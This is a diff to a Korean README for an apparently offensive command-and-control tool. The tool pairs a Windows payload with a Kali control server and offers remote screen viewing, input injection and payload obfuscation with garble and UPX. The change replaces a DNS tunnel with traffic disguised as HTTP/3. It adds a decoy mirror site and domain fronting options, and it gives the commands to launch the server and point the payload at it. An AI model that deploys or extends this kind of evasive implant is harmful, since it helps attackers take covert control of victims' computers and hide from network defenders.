@@ -10,7 +10,7 @@ Windows 실험용 payload와 Linux/Kali 제어 서버로 구성된 원격 관리
 | --- | --- |
 | `payload/` | Windows AMD64 클라이언트 payload |
 | `server/` | Linux/Kali 제어 서버와 웹 UI |
-| `protocol/` | 암호화 및 DNS 터널 프로토콜 |
+| `protocol/` | 암호화 및 HTTP/3 프로토콜 |
 | `server/web/` | 서버에 포함되는 웹 UI 및 noVNC 자산 |
 | `dist/` | 빌드 결과물 |
 | `Makefile` | 빌드와 테스트 명령 |
@@ -21,7 +21,7 @@ Windows 실험용 payload와 Linux/Kali 제어 서버로 구성된 원격 관리
 - 요청 기반 화면 캡처 및 브라우저 스트리밍
 - 키보드·마우스 입력 전송
 - 실험용 Windows 설정 제어
-- UDP DNS 채널과 QUIC 채널을 통한 세션 통신
+- HTTP/3(QUIC)로 위장한 단일 세션 채널
 - 세션별 AES-GCM 암호화
 - garble과 UPX를 이용한 payload 난독화
 
@@ -101,15 +101,18 @@ upx --best --lzma dist/test.exe
 서버에서 다음과 같이 실행합니다.
 
 ```bash
-./dist/c2server -udp 53 -quic :443 -http 8080
+./dist/c2server -h3 :443 -tls :443 -http 8080
 ```
 
 옵션:
 
 | 옵션 | 기본값 | 설명 |
 | --- | --- | --- |
-| `-udp` | `53` | DNS/UDP 수신 포트 |
-| `-quic` | `:443` | QUIC 수신 주소 |
+| `-h3` | `:443` | HTTP/3(QUIC) 수신 주소 |
+| `-tls` | `:443` | decoy 사이트 TCP 주소 (`0`이면 비활성) |
+| `-front` | `""` | 프런트 도메인 (기본: 서버 IP 기반 sslip.io) |
+| `-cert` | `""` | TLS 인증서 파일 (선택) |
+| `-key` | `""` | TLS 키 파일 (선택) |
 | `-http` | `8080` | 웹 UI 포트 |
 
 웹 UI는 서버의 `http://<server-address>:8080`에서 확인합니다.
@@ -120,7 +123,12 @@ payload 주소를 실행 시 지정할 수도 있습니다.
 test.exe -server 192.168.204.128
 ```
 
-서버는 UDP/53과 UDP/443을 사용하므로, 실험 환경의 방화벽과 VM 네트워크 설정에서 해당 포트를 허용해야 합니다.
+서버는 UDP/443(HTTP/3)과 TCP/443(decoy 미러)을 사용하므로, 실험 환경의 방화벽과 VM 네트워크 설정에서 해당 포트를 허용해야 합니다.
+
+### 운영 시 주의
+
+- **자체 서명 인증서**: `-cert`/`-key` 없이 실행하면 서버가 프런트 SAN으로 자체 서명 인증서를 생성합니다. 이때 브라우저는 인증서 경고를 표시합니다. 실제 도메인을 쓰려면 `-cert`/`-key`로 유효한 인증서를 지정하세요.
+- **동시 업그레이드**: 서버와 payload는 함께 업그레이드해야 합니다. 두 버전 사이에 와이어 호환성은 없습니다(예: DNS 경로를 제거한 서버는 그 이전 payload와 통신할 수 없습니다).
 
 ## 테스트
 
